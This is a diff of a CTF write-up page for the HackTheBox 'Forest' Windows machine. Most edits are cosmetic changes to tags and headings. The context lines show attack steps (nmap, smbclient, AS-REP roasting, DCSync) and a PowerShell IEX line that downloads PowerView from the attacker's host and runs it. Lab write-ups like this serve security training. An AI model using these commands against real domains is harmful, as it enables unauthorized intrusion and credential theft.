@@ -1,9 +1,25 @@
-﻿---
+---
 description: >-
-  Forest HackTheBox Easy Windows machine writeup covering AXFR - Domain Zone
-  Transfer Attack (Failed), RPC enumeration - Getting valid domain users,
-  Performing an AS-RepRoast attack with the obtained us
+  Forest HackTheBox Easy Windows machine writeup covering AXFR - Domain Zone Transfer Attack
+  (Failed), RPC Enumeration - Getting valid domain users, Performing an AS-RepRoast attack
+  with the obtained users, Cracking Hashes, with practical enumeration, exploitation,
+  foothold, and privilege escalation notes.
 icon: windows
+tags:
+  - ctf-writeup
+  - hackthebox
+  - hackthebox-machine
+  - windows
+  - easy
+  - forest
+  - axfr-domain-zone-transfer-attack-failed
+  - rpc-enumeration-getting-valid-domain-users
+  - cracking-hashes
+  - abusing-winrm-evilwinrm
+  - ldap-enumeration-ldapdomaindump
+  - bloodhound-enumeration
+  - penetration-testing
+  - privilege-escalation
 layout:
   width: default
   title:
@@ -19,7 +35,7 @@ layout:
   metadata:
     visible: true
   tags:
-    visible: true
+    visible: false
   actions:
     visible: true
 ---
@@ -36,7 +52,7 @@ layout:
 * Performing an AS-RepRoast attack with the obtained users
 * Cracking Hashes
 * Abusing WinRM - EvilWinRM
-* Ldap Enumeration - ldapdomaindump
+* LDAP Enumeration - ldapdomaindump
 * BloodHound Enumeration
 * Gathering system information with SharpHound.ps1 - PuckieStyle
 * Representing and visualizing data in BloodHound
@@ -47,7 +63,7 @@ layout:
 * DCSync Exploitation - Secretsdump.py
 {% endhint %}
 
-## Reconnaissance:
+## Reconnaissance
 
 **Workspace Setup:**
 
@@ -85,7 +101,7 @@ nmap -sCV -p88,135,139,389,445,464,593,636,3268,3269,5985,9389,47001,49664,49665
 
 ## **List and operation:** <a href="#enumeration-et-exploitation" id="enumeration-et-exploitation"></a>
 
-### **Recognition SMB:** <a href="#reconnaissance-smb" id="reconnaissance-smb"></a>
+### **SMB Reconnaissance:** <a href="#reconnaissance-smb" id="reconnaissance-smb"></a>
 
 Using CrackMapExec to identify the operating system
 
@@ -112,7 +128,7 @@ smbclient -L 10.10.10.161 -N
 
 <figure><img src="../../../.gitbook/assets/image (1565).png" alt=""><figcaption></figcaption></figure>
 
-### **Recognition RPC:** <a href="#reconnaissance-rpc" id="reconnaissance-rpc"></a>
+### **RPC Reconnaissance:** <a href="#reconnaissance-rpc" id="reconnaissance-rpc"></a>
 
 Use of rpcclient to interact with CPP services and collect resource information
 
@@ -237,7 +253,7 @@ download C:/Users/svc-alfresco/Desktop/bh/20240329121547_BloodHound.zip data.zip
 
 <figure><img src="../../../.gitbook/assets/image (1555).png" alt=""><figcaption></figcaption></figure>
 
-### BloodHound Analysis and Operations: <a href="#analyse-et-exploitation" id="analyse-et-exploitation"></a>
+### BloodHound Analysis and Operations <a href="#analyse-et-exploitation" id="analyse-et-exploitation"></a>
 
 #### Filtering data to find the shortest path to the domain administrator.
 
@@ -300,7 +316,7 @@ python3 -m http.server 80
 powershell "IEX(New-Object Net.WebClient).downloadString('http://10.10.14.11/PowerView.ps1')"
 ```
 
-## Vulnerability DCSync Attack: <a href="#vulnerabilite-dcsync-attack" id="vulnerabilite-dcsync-attack"></a>
+## Vulnerability DCSync Attack <a href="#vulnerabilite-dcsync-attack" id="vulnerabilite-dcsync-attack"></a>
 
 #### Run the Add-DomainObjectAcl command to get the hashes.
 
